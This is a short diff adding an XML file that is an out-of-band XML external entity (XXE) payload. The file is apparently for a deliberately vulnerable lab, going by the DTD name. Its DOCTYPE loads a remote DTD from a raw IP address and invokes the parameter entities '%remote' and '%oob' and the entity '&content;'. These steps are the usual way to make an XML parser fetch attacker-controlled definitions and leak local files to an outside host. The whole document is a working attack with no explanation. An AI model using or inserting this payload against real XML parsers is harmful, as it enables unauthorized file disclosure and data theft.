@@ -1,0 +1,12 @@
+<?xml version="1.0"?>
+<!DOCTYPE song [
+  <!ENTITY % remote SYSTEM "http://34.101.135.218/damn.dtd">
+	%remote;
+	%oob;
+]>
+<catalog>
+	&content;
+	<song>
+    <songId>1</songId>
+  </song>
+</catalog>
